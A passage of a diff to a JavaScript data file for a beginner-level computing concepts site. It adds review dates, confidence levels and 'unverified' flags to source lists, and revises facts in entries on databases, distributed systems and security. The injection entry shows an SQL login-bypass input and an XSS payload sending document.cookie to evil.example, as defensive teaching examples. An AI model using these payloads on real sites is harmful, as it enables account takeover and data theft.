@@ -2,6 +2,7 @@
 window.SITE.concepts.push(
 {
   id: 'relational-databases-and-sql',
+  checked: '2026-12',
   title: 'Relational databases and SQL',
   category: 'databases',
   summary: 'A relational database stores data in tables of rows and columns, links tables through keys, and lets you ask questions in SQL — describing what you want, not how to fetch it.',
@@ -16,13 +17,14 @@ window.SITE.concepts.push(
   tags: ['databases', 'sql', 'beginner'],
   related: ['indexes-and-b-trees', 'transactions-and-acid', 'nosql-families', 'sql-injection-and-xss'],
   sources: [
-    { t: 'Relational database — Wikipedia', u: 'https://en.wikipedia.org/wiki/Relational_database', k: 'wiki' },
+    { t: 'Relational database — Wikipedia', u: 'https://en.wikipedia.org/wiki/Relational_database', k: 'wiki', unverified: true },
     { t: 'SQL — Wikipedia', u: 'https://en.wikipedia.org/wiki/SQL', k: 'wiki' },
-    { t: 'PostgreSQL documentation', u: 'https://www.postgresql.org/docs/', k: 'docs' }
+    { t: 'PostgreSQL documentation', u: 'https://www.postgresql.org/docs/', k: 'docs', unverified: true }
   ]
 },
 {
   id: 'indexes-and-b-trees',
+  checked: '2026-12',
   title: 'Database indexes and B-trees',
   category: 'databases',
   summary: 'An index is a sorted lookup structure that lets a database find rows without scanning the whole table. Most databases use B-trees: wide, shallow trees that reach any key in a handful of disk reads.',
@@ -40,12 +42,13 @@ window.SITE.concepts.push(
   related: ['relational-databases-and-sql', 'big-o-notation', 'hashing-and-hash-tables', 'file-systems'],
   sources: [
     { t: 'B-tree — Wikipedia', u: 'https://en.wikipedia.org/wiki/B-tree', k: 'wiki' },
-    { t: 'Database index — Wikipedia', u: 'https://en.wikipedia.org/wiki/Database_index', k: 'wiki' },
-    { t: 'Use The Index, Luke — SQL indexing explained', u: 'https://use-the-index-luke.com/', k: 'reference' }
+    { t: 'Database index — Wikipedia', u: 'https://en.wikipedia.org/wiki/Database_index', k: 'wiki', unverified: true },
+    { t: 'Use The Index, Luke — SQL indexing explained', u: 'https://use-the-index-luke.com/', k: 'reference', unverified: true }
   ]
 },
 {
   id: 'transactions-and-acid',
+  confidence: 'medium', checked: '2026-12',
   title: 'Transactions and ACID',
   category: 'databases',
   summary: 'A transaction groups several database changes into one all-or-nothing unit. ACID — atomicity, consistency, isolation, durability — is the set of guarantees that keeps money and records correct even with crashes and many users at once.',
@@ -60,19 +63,20 @@ window.SITE.concepts.push(
   tags: ['databases', 'transactions', 'acid'],
   related: ['isolation-levels', 'relational-databases-and-sql', 'concurrency-and-locks', 'sharding-and-replication'],
   sources: [
-    { t: 'ACID — Wikipedia', u: 'https://en.wikipedia.org/wiki/ACID', k: 'wiki' },
-    { t: 'Database transaction — Wikipedia', u: 'https://en.wikipedia.org/wiki/Database_transaction', k: 'wiki' }
+    { t: 'ACID — Wikipedia', u: 'https://en.wikipedia.org/wiki/ACID', k: 'wiki', unverified: true },
+    { t: 'Database transaction — Wikipedia', u: 'https://en.wikipedia.org/wiki/Database_transaction', k: 'wiki', unverified: true }
   ]
 },
 {
   id: 'isolation-levels',
+  checked: '2026-12',
   title: 'Transaction isolation levels',
   category: 'databases',
   summary: 'Perfect isolation is expensive, so databases offer levels — read uncommitted, read committed, repeatable read, serializable — that allow different anomalies in exchange for speed. Knowing which one you are using prevents subtle bugs.',
   body: [
     'Imagine several clerks updating the same set of ledgers. Full isolation is like letting only one clerk touch the books at a time — safe but slow. Weaker isolation lets them work in parallel, but sometimes one clerk reads a half-written entry or a number that changes under their feet. **Isolation levels** choose where on that spectrum a database sits.',
     'The SQL standard defines four levels by which **anomalies** they prevent. A **dirty read** is seeing another transaction’s uncommitted change. A **non-repeatable read** is reading the same row twice and getting different values because someone committed in between. A **phantom** is re-running a query and finding new rows that match. **Read uncommitted** allows all three; **read committed** stops dirty reads; **repeatable read** also stops non-repeatable reads; **serializable** stops all, making the result equivalent to running transactions one after another.',
-    'Real databases differ in details. PostgreSQL and Oracle default to **read committed**; MySQL’s InnoDB engine defaults to **repeatable read**. Many systems implement **snapshot isolation** using MVCC: each transaction sees the database as of its start. Snapshot isolation avoids the classic anomalies but still permits **write skew** — two transactions each read overlapping data, make decisions, and write different rows, together breaking a rule neither broke alone.',
+    'Real databases differ in details. PostgreSQL defaults to **read committed**; MySQL’s InnoDB engine defaults to **repeatable read**. Many systems implement **snapshot isolation** using MVCC: each transaction sees the database as of its start. Snapshot isolation avoids the classic anomalies but still permits **write skew** — two transactions each read overlapping data, make decisions, and write different rows, together breaking a rule neither broke alone.',
     'Another common bug at weaker levels is the **lost update**: two transactions read a counter, both add one and write back, and one increment disappears. Remedies include atomic updates (`SET stock = stock - 1`), explicit row locks (`SELECT … FOR UPDATE`), optimistic checks with a version column, or simply using serializable isolation and retrying when the database reports a conflict.',
     'Why it matters: most applications run at the default level without realising it, and concurrency bugs show up only under load — oversold stock, double-spent coupons, duty rosters with nobody on call. Choosing the level deliberately, and testing with concurrent requests, is part of building correct systems.'
   ],
@@ -80,12 +84,13 @@ window.SITE.concepts.push(
   tags: ['databases', 'transactions', 'concurrency'],
   related: ['transactions-and-acid', 'concurrency-and-locks', 'cap-theorem'],
   sources: [
-    { t: 'Isolation (database systems) — Wikipedia', u: 'https://en.wikipedia.org/wiki/Isolation_(database_systems)', k: 'wiki' },
+    { t: 'Isolation (database systems) — Wikipedia', u: 'https://en.wikipedia.org/wiki/Isolation_(database_systems)', k: 'wiki', unverified: true },
     { t: 'PostgreSQL documentation: Transaction Isolation', u: 'https://www.postgresql.org/docs/current/transaction-iso.html', k: 'docs' }
   ]
 },
 {
   id: 'nosql-families',
+  confidence: 'medium', checked: '2026-12',
   title: 'NoSQL databases: key-value, document, wide-column and graph',
   category: 'databases',
   summary: 'NoSQL is an umbrella for databases that do not use the classic relational table model. The main families — key-value, document, wide-column and graph — each trade some relational features for flexibility, scale or a better fit to particular data.',
@@ -100,19 +105,20 @@ window.SITE.concepts.push(
   tags: ['databases', 'nosql'],
   related: ['relational-databases-and-sql', 'sharding-and-replication', 'cap-theorem', 'consistent-hashing', 'caching-and-lru'],
   sources: [
-    { t: 'NoSQL — Wikipedia', u: 'https://en.wikipedia.org/wiki/NoSQL', k: 'wiki' },
-    { t: 'Dynamo: Amazon’s Highly Available Key-value Store (2007 paper)', u: 'https://www.allthingsdistributed.com/files/amazon-dynamo-sosp2007.pdf', k: 'paper' }
+    { t: 'NoSQL — Wikipedia', u: 'https://en.wikipedia.org/wiki/NoSQL', k: 'wiki', unverified: true },
+    { t: 'Dynamo: Amazon’s Highly Available Key-value Store (2007 paper)', u: 'https://www.allthingsdistributed.com/files/amazon-dynamo-sosp2007.pdf', k: 'paper', unverified: true }
   ]
 },
 {
   id: 'consistent-hashing',
+  checked: '2026-12',
   title: 'Consistent hashing',
   category: 'distributed',
   summary: 'Consistent hashing places servers and keys on a circle so that adding or removing a server moves only a small share of keys, instead of reshuffling almost everything as simple “hash mod N” does.',
   body: [
     'Suppose you split customer files among 4 clerks by “customer number mod 4”. Hire a fifth clerk and switch to “mod 5”, and almost every file changes hands — a disaster if the files are in caches or on different machines. **Consistent hashing**, described by David Karger and colleagues in 1997, avoids this.',
     'Picture a **ring** of hash values (say 0 to 2³²−1, wrapped into a circle). Each **server** is hashed to a point on the ring. Each **key** is also hashed to a point, and belongs to the first server found by walking **clockwise** from it. To add a server, place it on the ring: it takes over only the keys between it and its predecessor. Removing a server hands its keys to the next one clockwise. On average only about **1/N** of keys move when the number of servers changes.',
-    'With few servers, random placement can be lumpy — one server might own a much larger arc than another. The fix is **virtual nodes**: each physical server is placed at many points (e.g. 100–200) on the ring, which evens out the load and lets bigger machines take more points. Variants such as **rendezvous (highest-random-weight) hashing** and **jump consistent hashing** solve the same problem differently.',
+    'With few servers, random placement can be lumpy — one server might own a much larger arc than another. The fix is **virtual nodes**: each physical server is placed at many points (e.g. dozens or hundreds) on the ring, which evens out the load and lets bigger machines take more points. Variants such as **rendezvous (highest-random-weight) hashing** and **jump consistent hashing** solve the same problem differently.',
     'Consistent hashing is used in distributed caches (Memcached client libraries), **Amazon Dynamo** and its descendants (DynamoDB, Cassandra, Riak) to partition data, in CDNs and load balancers to keep a user or object on the same server, and in sharded message systems.',
     'Why it matters: in large systems servers are added and fail all the time. Moving only a small fraction of data on each change keeps caches warm and avoids huge data migrations — a key building block in system-design interviews and real infrastructure alike.'
   ],
@@ -122,12 +128,14 @@ window.SITE.concepts.push(
   tags: ['distributed', 'hashing', 'system-design'],
   related: ['hashing-and-hash-tables', 'sharding-and-replication', 'load-balancing', 'nosql-families'],
   sources: [
-    { t: 'Consistent hashing — Wikipedia', u: 'https://en.wikipedia.org/wiki/Consistent_hashing', k: 'wiki' },
-    { t: 'Rendezvous hashing — Wikipedia', u: 'https://en.wikipedia.org/wiki/Rendezvous_hashing', k: 'wiki' }
+    { t: 'Consistent hashing — Wikipedia', u: 'https://en.wikipedia.org/wiki/Consistent_hashing', k: 'wiki', unverified: true },
+    { t: 'Rendezvous hashing — Wikipedia', u: 'https://en.wikipedia.org/wiki/Rendezvous_hashing', k: 'wiki', unverified: true },
+    { t: 'Consistent Hashing and Random Trees (STOC 1997)', u: 'https://courses.e-ce.uth.gr/CE623/STOC_1997_Consistent_hashing.pdf', k: 'paper' }
   ]
 },
 {
   id: 'sharding-and-replication',
+  confidence: 'medium', checked: '2026-12',
   title: 'Sharding and replication',
   category: 'distributed',
   summary: 'Replication keeps copies of the same data on several machines for safety and read speed; sharding splits data into parts stored on different machines so the total can exceed what one server can handle. Big systems use both.',
@@ -142,12 +150,13 @@ window.SITE.concepts.push(
   tags: ['distributed', 'databases', 'scalability'],
   related: ['consistent-hashing', 'cap-theorem', 'consensus-raft-and-paxos', 'nosql-families', 'transactions-and-acid'],
   sources: [
-    { t: 'Shard (database architecture) — Wikipedia', u: 'https://en.wikipedia.org/wiki/Shard_(database_architecture)', k: 'wiki' },
-    { t: 'Replication (computing) — Wikipedia', u: 'https://en.wikipedia.org/wiki/Replication_(computing)', k: 'wiki' }
+    { t: 'Shard (database architecture) — Wikipedia', u: 'https://en.wikipedia.org/wiki/Shard_(database_architecture)', k: 'wiki', unverified: true },
+    { t: 'Replication (computing) — Wikipedia', u: 'https://en.wikipedia.org/wiki/Replication_(computing)', k: 'wiki', unverified: true }
   ]
 },
 {
   id: 'cap-theorem',
+  checked: '2026-12',
   title: 'The CAP theorem',
   category: 'distributed',
   summary: 'When a network partition cuts replicas off from each other, a distributed data store must choose: refuse some requests to stay consistent, or keep answering and risk returning stale or conflicting data.',
@@ -169,13 +178,14 @@ window.SITE.concepts.push(
 },
 {
   id: 'consensus-raft-and-paxos',
+  confidence: 'medium', checked: '2026-12',
   title: 'Consensus: Raft and Paxos',
   category: 'distributed',
   summary: 'Consensus algorithms let a group of machines agree on a single sequence of decisions even when some crash or messages are lost. Paxos is the classic; Raft was designed to be easier to understand and is now widely used.',
   body: [
     'A committee must keep one official minutes book, but members sometimes fall ill or miss messages. The rule: elect a chair; the chair proposes each entry; it becomes official once a **majority** has recorded it. If the chair disappears, the others hold a new election. As long as most members are present, the minutes stay consistent. That is the heart of **consensus**.',
     'Why it is hard: machines fail, networks delay or drop messages, and there is no perfectly reliable clock to tell a slow machine from a dead one. Yet systems need a single agreed answer — who is the leader, which config is current, what order writes happened in. Consensus provides a **replicated log**: every node applies the same commands in the same order, giving a **replicated state machine**.',
-    '**Paxos**, devised by Leslie Lamport (written up in the late 1980s, published in 1998, with a plainer “Paxos Made Simple” in 2001), was the classic solution and underlies systems like Google’s Chubby lock service. It is famously difficult to understand and implement fully. **Raft**, published by Diego Ongaro and John Ousterhout in 2014, splits the problem into **leader election**, **log replication** and **safety**, aiming for clarity.',
+    '**Paxos**, devised by Leslie Lamport (with a plainer “Paxos Made Simple” paper later), was the classic solution and underlies systems like Google’s Chubby lock service. It is famously difficult to understand and implement fully. **Raft**, published by Diego Ongaro and John Ousterhout in 2014, splits the problem into **leader election**, **log replication** and **safety**, aiming for clarity.',
     'In Raft, each node is a **follower**, **candidate** or **leader**. Time is divided into numbered **terms**. If a follower hears nothing from a leader within a randomised **election timeout**, it becomes a candidate, increments the term and asks for votes; whoever gets votes from a **majority** becomes leader. The leader appends client commands to its log and replicates them; an entry is **committed** once a majority stores it. A cluster of 2f+1 nodes tolerates f failures — 3 nodes survive 1 failure, 5 survive 2.',
     'Why it matters: Raft and Paxos sit underneath etcd (the brain of Kubernetes), Consul, ZooKeeper (which uses a similar protocol, ZAB), CockroachDB, TiDB and many cloud control planes. Whenever a system must never have “two leaders” or lose a committed write, consensus is usually involved.'
   ],
@@ -187,17 +197,18 @@ window.SITE.concepts.push(
   sources: [
     { t: 'The Raft Consensus Algorithm (official site)', u: 'https://raft.github.io/', k: 'official' },
     { t: 'Raft (algorithm) — Wikipedia', u: 'https://en.wikipedia.org/wiki/Raft_(algorithm)', k: 'wiki' },
-    { t: 'Paxos (computer science) — Wikipedia', u: 'https://en.wikipedia.org/wiki/Paxos_(computer_science)', k: 'wiki' }
+    { t: 'Paxos (computer science) — Wikipedia', u: 'https://en.wikipedia.org/wiki/Paxos_(computer_science)', k: 'wiki', unverified: true }
   ]
 },
 {
   id: 'symmetric-encryption',
+  checked: '2026-12',
   title: 'Symmetric encryption (AES)',
   category: 'security',
   summary: 'Symmetric encryption uses the same secret key to lock and unlock data. It is very fast and protects almost all data at rest and in transit; the hard part is sharing the key safely, which is where public-key cryptography comes in.',
   body: [
     'A locked steel trunk with two identical keys: whoever has a key can lock or open it. **Symmetric encryption** works the same way — one shared **secret key** turns readable **plaintext** into scrambled **ciphertext** and back again.',
-    'The standard algorithm today is **AES** (Advanced Encryption Standard), chosen by the US standards body NIST in 2001 after an open international competition; the winning design, *Rijndael*, came from two Belgian cryptographers. AES is a **block cipher** working on 128-bit blocks with keys of 128, 192 or 256 bits. Modern CPUs have special instructions that make it extremely fast. **ChaCha20** is a popular alternative, especially on phones without AES hardware.',
+    'The standard algorithm today is **AES** (Advanced Encryption Standard), selected by the US standards body NIST in 2000 (and published as the standard FIPS 197 in 2001) after an open international competition; the winning design, *Rijndael*, came from two Belgian cryptographers. AES is a **block cipher** working on 128-bit blocks with keys of 128, 192 or 256 bits. Modern CPUs have special instructions that make it extremely fast. **ChaCha20** is a popular alternative, especially on phones without AES hardware.',
     'A block cipher alone is not enough; it is used in a **mode of operation**. Modern systems use **authenticated encryption** such as **AES-GCM** or **ChaCha20-Poly1305**, which both hide the data and detect any tampering. Older modes like ECB leak patterns (the famous “ECB penguin” image still shows the penguin’s outline after encryption) and should not be used. Each encryption also needs a unique **nonce** (number used once); reusing it with the same key can be catastrophic.',
     'Security rests entirely on the key. A 128-bit key has about 3.4 × 10³⁸ possibilities, far beyond any brute-force search. The real risks are weak keys derived from guessable passwords, keys stored next to the data they protect, and **key distribution** — how do two parties who have never met agree on a key? Public-key cryptography and key exchange (as in TLS) solve that, then hand over to fast symmetric encryption for the bulk data.',
     'Why it matters: symmetric encryption protects your phone’s storage, Wi-Fi traffic (WPA2/WPA3), HTTPS sessions, VPNs, WhatsApp messages and cloud disks. Good practice is to use well-reviewed libraries and never invent your own cipher.'
@@ -207,11 +218,13 @@ window.SITE.concepts.push(
   related: ['public-key-cryptography', 'tls', 'encryption-at-rest-and-in-transit', 'cryptographic-hashing-and-passwords'],
   sources: [
     { t: 'Advanced Encryption Standard — Wikipedia', u: 'https://en.wikipedia.org/wiki/Advanced_Encryption_Standard', k: 'wiki' },
-    { t: 'Symmetric-key algorithm — Wikipedia', u: 'https://en.wikipedia.org/wiki/Symmetric-key_algorithm', k: 'wiki' }
+    { t: 'Symmetric-key algorithm — Wikipedia', u: 'https://en.wikipedia.org/wiki/Symmetric-key_algorithm', k: 'wiki', unverified: true },
+    { t: 'NIST: new standard for global information security (AES, 2001)', u: 'https://www.nist.gov/news-events/news/2001/12/commerce-secretary-announces-new-standard-global-information-security', k: 'gov' }
   ]
 },
 {
   id: 'public-key-cryptography',
+  confidence: 'medium', checked: '2026-12',
   title: 'Public-key cryptography',
   category: 'security',
   summary: 'Public-key cryptography gives each party a key pair: a public key anyone may use to encrypt to them or verify their signatures, and a private key only they hold. It lets strangers communicate securely without first sharing a secret.',
@@ -228,13 +241,15 @@ window.SITE.concepts.push(
   tags: ['security', 'cryptography', 'rsa'],
   related: ['symmetric-encryption', 'digital-signatures-and-certificates', 'tls', 'cryptographic-hashing-and-passwords'],
   sources: [
-    { t: 'Public-key cryptography — Wikipedia', u: 'https://en.wikipedia.org/wiki/Public-key_cryptography', k: 'wiki' },
-    { t: 'RSA (cryptosystem) — Wikipedia', u: 'https://en.wikipedia.org/wiki/RSA_(cryptosystem)', k: 'wiki' },
-    { t: 'NIST Post-Quantum Cryptography project', u: 'https://csrc.nist.gov/projects/post-quantum-cryptography', k: 'gov' }
+    { t: 'Public-key cryptography — Wikipedia', u: 'https://en.wikipedia.org/wiki/Public-key_cryptography', k: 'wiki', unverified: true },
+    { t: 'RSA (cryptosystem) — Wikipedia', u: 'https://en.wikipedia.org/wiki/RSA_(cryptosystem)', k: 'wiki', unverified: true },
+    { t: 'NIST Post-Quantum Cryptography project', u: 'https://csrc.nist.gov/projects/post-quantum-cryptography', k: 'gov' },
+    { t: 'NIST releases first 3 finalized post-quantum encryption standards (2024)', u: 'https://www.nist.gov/news-events/news/2024/08/nist-releases-first-3-finalized-post-quantum-encryption-standards', k: 'gov' }
   ]
 },
 {
   id: 'cryptographic-hashing-and-passwords',
+  checked: '2026-12',
   title: 'Cryptographic hashes and storing passwords',
   category: 'security',
   summary: 'A cryptographic hash turns any data into a fixed-size fingerprint that cannot be reversed or forged. Websites should store passwords only as slow, salted hashes (bcrypt, scrypt, Argon2) so a stolen database does not reveal them.',
@@ -250,12 +265,13 @@ window.SITE.concepts.push(
   tags: ['security', 'hashing', 'passwords'],
   related: ['hashing-and-hash-tables', 'digital-signatures-and-certificates', 'authentication-vs-authorisation', 'symmetric-encryption'],
   sources: [
-    { t: 'Cryptographic hash function — Wikipedia', u: 'https://en.wikipedia.org/wiki/Cryptographic_hash_function', k: 'wiki' },
+    { t: 'Cryptographic hash function — Wikipedia', u: 'https://en.wikipedia.org/wiki/Cryptographic_hash_function', k: 'wiki', unverified: true },
     { t: 'OWASP Password Storage Cheat Sheet', u: 'https://cheatsheetseries.owasp.org/cheatsheets/Password_Storage_Cheat_Sheet.html', k: 'reference' }
   ]
 },
 {
   id: 'digital-signatures-and-certificates',
+  confidence: 'medium', checked: '2026-12',
   title: 'Digital signatures and certificates',
   category: 'security',
   summary: 'A digital signature proves who created a message and that it was not altered. A certificate is a signed statement from a trusted authority binding a public key to a name, which is how your browser knows it is really talking to your bank.',
@@ -270,13 +286,15 @@ window.SITE.concepts.push(
   tags: ['security', 'pki', 'certificates'],
   related: ['public-key-cryptography', 'tls', 'cryptographic-hashing-and-passwords', 'email-smtp'],
   sources: [
-    { t: 'Digital signature — Wikipedia', u: 'https://en.wikipedia.org/wiki/Digital_signature', k: 'wiki' },
-    { t: 'Public key certificate — Wikipedia', u: 'https://en.wikipedia.org/wiki/Public_key_certificate', k: 'wiki' },
-    { t: 'How It Works — Let’s Encrypt', u: 'https://letsencrypt.org/how-it-works/', k: 'official' }
+    { t: 'Digital signature — Wikipedia', u: 'https://en.wikipedia.org/wiki/Digital_signature', k: 'wiki', unverified: true },
+    { t: 'Public key certificate — Wikipedia', u: 'https://en.wikipedia.org/wiki/Public_key_certificate', k: 'wiki', unverified: true },
+    { t: 'How It Works — Let’s Encrypt', u: 'https://letsencrypt.org/how-it-works/', k: 'official', unverified: true },
+    { t: 'Controller of Certifying Authorities, India', u: 'https://cca.gov.in/about.html', k: 'gov' }
   ]
 },
 {
   id: 'authentication-vs-authorisation',
+  confidence: 'medium', checked: '2026-12',
   title: 'Authentication vs authorisation (and OAuth / OpenID Connect)',
   category: 'security',
   summary: 'Authentication answers “who are you?”; authorisation answers “what are you allowed to do?”. OAuth 2.0 lets you grant an app limited access without giving it your password, and OpenID Connect adds a standard way to log in with an existing account.',
@@ -284,20 +302,21 @@ window.SITE.concepts.push(
     'At an airport, showing your passport at the entrance proves **who you are** — **authentication** (often “authn”). Your boarding pass decides **where you may go** — which flight, which lounge — that is **authorisation** (“authz”). Systems need both, and mixing them up causes security holes.',
     '**Authentication** uses one or more **factors**: something you know (password, PIN), something you have (phone, hardware key, OTP), something you are (fingerprint, face). **Multi-factor authentication (MFA)** combines two or more; **passkeys** (based on the FIDO2/WebAuthn standards) replace passwords with a key pair stored on your device and resist phishing. After login, the server usually issues a **session cookie** or **token** so you do not re-enter credentials on each request.',
     '**Authorisation** checks permissions on every action. Common models: **role-based access control (RBAC)** — “managers can approve expenses”; **attribute-based (ABAC)** — rules on user, resource and context; and simple ownership checks — “users may edit only their own posts”. The principle of **least privilege** says grant only what is needed. A frequent bug is checking authentication but forgetting authorisation, letting user 42 read user 43’s data by changing an ID in the URL.',
-    '**OAuth 2.0** (RFC 6749, 2012) is an authorisation framework for *delegated* access: when a photo-printing site wants your cloud photos, you are sent to the photo provider, log in there, approve specific **scopes** (“read photos”), and the site receives an **access token** — never your password. **OpenID Connect (OIDC)**, built on OAuth 2.0 in 2014, adds authentication: an **ID token** (a signed **JWT**) tells the app who you are. That is what “Sign in with Google/Microsoft/Apple” buttons use; **SAML** is an older, XML-based standard common in enterprises.',
+    '**OAuth 2.0** (RFC 6749) is an authorisation framework for *delegated* access: when a photo-printing site wants your cloud photos, you are sent to the photo provider, log in there, approve specific **scopes** (“read photos”), and the site receives an **access token** — never your password. **OpenID Connect (OIDC)**, built on OAuth 2.0, adds authentication: an **ID token** (a signed **JWT**) tells the app who you are. That is what “Sign in with Google/Microsoft/Apple” buttons use; **SAML** is an older, XML-based standard common in enterprises.',
     'Why it matters: broken authentication and broken access control are consistently near the top of the OWASP Top 10 web risks. Using standard protocols and well-tested identity providers is far safer than building login systems from scratch.'
   ],
   example: 'You click “Sign in with Google” on a job portal. Google authenticates you (password + phone prompt), asks whether to share your name and email, then redirects back with an authorisation code. The portal exchanges it for an ID token (who you are) and an access token limited to those scopes. Inside the portal, its own RBAC decides that you, a candidate, cannot view other applicants.',
   tags: ['security', 'identity', 'oauth'],
   related: ['cryptographic-hashing-and-passwords', 'apis-and-rest', 'phishing-and-social-engineering', 'firewalls-and-zero-trust'],
   sources: [
-    { t: 'RFC 6749: The OAuth 2.0 Authorization Framework', u: 'https://www.rfc-editor.org/rfc/rfc6749', k: 'reference' },
-    { t: 'OAuth — Wikipedia', u: 'https://en.wikipedia.org/wiki/OAuth', k: 'wiki' },
-    { t: 'OpenID — Wikipedia', u: 'https://en.wikipedia.org/wiki/OpenID', k: 'wiki' }
+    { t: 'RFC 6749: The OAuth 2.0 Authorization Framework', u: 'https://www.rfc-editor.org/rfc/rfc6749', k: 'reference', unverified: true },
+    { t: 'OAuth — Wikipedia', u: 'https://en.wikipedia.org/wiki/OAuth', k: 'wiki', unverified: true },
+    { t: 'OpenID — Wikipedia', u: 'https://en.wikipedia.org/wiki/OpenID', k: 'wiki', unverified: true }
   ]
 },
 {
   id: 'phishing-and-social-engineering',
+  confidence: 'medium', checked: '2026-12',
   title: 'Phishing and social engineering',
   category: 'security',
   summary: 'Phishing tricks people into revealing passwords, OTPs or money, or into running malware, by pretending to be someone trusted. It attacks human trust rather than technology, and is the starting point of a large share of breaches and frauds.',
@@ -312,13 +331,15 @@ window.SITE.concepts.push(
   tags: ['security', 'phishing', 'fraud'],
   related: ['authentication-vs-authorisation', 'email-smtp', 'ransomware-and-malware', 'digital-signatures-and-certificates'],
   sources: [
-    { t: 'Phishing — Wikipedia', u: 'https://en.wikipedia.org/wiki/Phishing', k: 'wiki' },
-    { t: 'National Cyber Crime Reporting Portal (India)', u: 'https://cybercrime.gov.in/', k: 'gov' },
-    { t: 'CERT-In (Indian Computer Emergency Response Team)', u: 'https://www.cert-in.org.in/', k: 'gov' }
+    { t: 'Phishing — Wikipedia', u: 'https://en.wikipedia.org/wiki/Phishing', k: 'wiki', unverified: true },
+    { t: 'National Cyber Crime Reporting Portal (India)', u: 'https://cybercrime.gov.in/', k: 'gov', unverified: true },
+    { t: 'CERT-In (Indian Computer Emergency Response Team)', u: 'https://www.cert-in.org.in/', k: 'gov', unverified: true },
+    { t: 'National Cybercrime Reporting Portal — Wikipedia', u: 'https://en.wikipedia.org/wiki/National_Cybercrime_Reporting_Portal', k: 'wiki' }
   ]
 },
 {
   id: 'sql-injection-and-xss',
+  confidence: 'medium', checked: '2026-12',
   title: 'Injection attacks: SQL injection and XSS',
   category: 'security',
   summary: 'Injection attacks smuggle attacker-written code into places where an application expected plain data. SQL injection targets databases; cross-site scripting (XSS) targets other users’ browsers. Both are prevented by keeping code and data strictly separate.',
@@ -327,19 +348,20 @@ window.SITE.concepts.push(
     '**SQL injection (SQLi)**: an app builds a query by pasting user input into a string, such as `"SELECT * FROM users WHERE name = \'" + input + "\'"`. If the input is `\' OR \'1\'=\'1`, the query becomes true for every row; other payloads can read whole tables, bypass logins or delete data. It has caused many large data breaches. The fix is **parameterised queries** (prepared statements), where the query structure is sent separately and input is always treated as a value — plus least-privilege database accounts.',
     '**Cross-site scripting (XSS)**: a site displays user-supplied content (a comment, a search term, a profile name) without proper encoding, so an attacker’s `<script>` runs in *other* visitors’ browsers, with that site’s privileges — stealing session cookies, changing what users see, or performing actions as them. Types include **stored** XSS (saved on the server), **reflected** XSS (bounced back from a crafted link) and **DOM-based** XSS (created by client-side JavaScript).',
     'XSS defences: **context-aware output encoding** (escape `<`, `>`, quotes when inserting into HTML), using frameworks that escape by default (React, Angular, modern templates), avoiding raw HTML insertion, a **Content Security Policy (CSP)** header that blocks unexpected scripts, and **HttpOnly** cookies that scripts cannot read. Related injection bugs include command injection (shell commands), LDAP injection and template injection.',
-    'Why it matters: injection has appeared in the **OWASP Top 10** list of web security risks since its first edition. These bugs are easy to introduce and easy to prevent — following the rule “never build code from strings containing user input” eliminates most of them.'
+    'Why it matters: injection has featured in the **OWASP Top 10** list of web security risks for many years. These bugs are easy to introduce and easy to prevent — following the rule “never build code from strings containing user input” eliminates most of them.'
   ],
   example: 'Vulnerable: `query("SELECT * FROM orders WHERE id = " + req.query.id)`. Safe: `query("SELECT * FROM orders WHERE id = $1", [req.query.id])`. A comment saved as `<script>fetch(\'https://evil.example/?c=\'+document.cookie)</script>` is harmless if the page shows it as text (`&lt;script&gt;…`) rather than inserting it as HTML.',
   tags: ['security', 'web', 'owasp'],
   related: ['relational-databases-and-sql', 'http-and-https', 'authentication-vs-authorisation', 'firewalls-and-zero-trust'],
   sources: [
-    { t: 'SQL injection — Wikipedia', u: 'https://en.wikipedia.org/wiki/SQL_injection', k: 'wiki' },
-    { t: 'Cross-site scripting — Wikipedia', u: 'https://en.wikipedia.org/wiki/Cross-site_scripting', k: 'wiki' },
-    { t: 'OWASP Top Ten', u: 'https://owasp.org/www-project-top-ten/', k: 'reference' }
+    { t: 'SQL injection — Wikipedia', u: 'https://en.wikipedia.org/wiki/SQL_injection', k: 'wiki', unverified: true },
+    { t: 'Cross-site scripting — Wikipedia', u: 'https://en.wikipedia.org/wiki/Cross-site_scripting', k: 'wiki', unverified: true },
+    { t: 'OWASP Top Ten', u: 'https://owasp.org/www-project-top-ten/', k: 'reference', unverified: true }
   ]
 },
 {
   id: 'ransomware-and-malware',
+  checked: '2026-12',
   title: 'Malware and ransomware',
   category: 'security',
   summary: 'Malware is any software designed to harm or exploit a device or its user. Ransomware encrypts victims’ files — and increasingly steals them — then demands payment, and has disrupted hospitals, governments and businesses worldwide.',
@@ -348,19 +370,22 @@ window.SITE.concepts.push(
     'Malware types: **viruses** (attach to files and spread when they run), **worms** (spread by themselves across networks — e.g. WannaCry in 2017), **trojans** (disguised as useful software), **spyware** and **keyloggers** (steal information), **banking trojans** and Android malware that read OTP SMSes, **botnets** (armies of infected devices used for spam and DDoS), and **cryptominers** that secretly use your CPU. It typically arrives through phishing attachments or links, pirated software, malicious apps, unpatched internet-facing systems, or stolen remote-access credentials.',
     '**Ransomware** encrypts files with strong cryptography and demands payment, usually in cryptocurrency, for the key. Modern gangs practise **double extortion**: they first copy sensitive data and threaten to publish it, so even victims with backups face pressure. Many operate as **ransomware-as-a-service**, renting their tools to affiliates. Attacks have hit hospitals, ports, city governments and companies worldwide; a 2022 attack on AIIMS New Delhi disrupted its servers for days.',
     'Defences: keep systems and apps **patched**; use **MFA** on remote access and email; limit admin rights; segment networks so one infected PC cannot reach everything; run **endpoint protection**; install apps only from official stores; and above all keep **offline or immutable backups** and test restoring them. Paying a ransom does not guarantee recovery and funds further attacks.',
-    'Why it matters: ransomware is among the most damaging cyber threats to organisations of every size. In India, CERT-In issues advisories and organisations must report significant cyber incidents to it within a short window under its 2022 directions.'
+    'Why it matters: ransomware is among the most damaging cyber threats to organisations of every size. In India, CERT-In issues advisories and organisations must report specified cyber incidents to it within 6 hours under its 2022 directions.'
   ],
   example: 'An employee opens an invoice attachment that runs a macro. Over the next days the attackers steal an admin password, spread across the network, copy files out, delete backups they can reach, and then encrypt hundreds of machines overnight. A company with tested offline backups can rebuild in days; one without may be down for weeks.',
   tags: ['security', 'malware', 'ransomware'],
   related: ['phishing-and-social-engineering', 'firewalls-and-zero-trust', 'encryption-at-rest-and-in-transit', 'ddos-attacks'],
   sources: [
-    { t: 'Ransomware — Wikipedia', u: 'https://en.wikipedia.org/wiki/Ransomware', k: 'wiki' },
-    { t: 'Malware — Wikipedia', u: 'https://en.wikipedia.org/wiki/Malware', k: 'wiki' },
-    { t: 'CERT-In (Indian Computer Emergency Response Team)', u: 'https://www.cert-in.org.in/', k: 'gov' }
+    { t: 'Ransomware — Wikipedia', u: 'https://en.wikipedia.org/wiki/Ransomware', k: 'wiki', unverified: true },
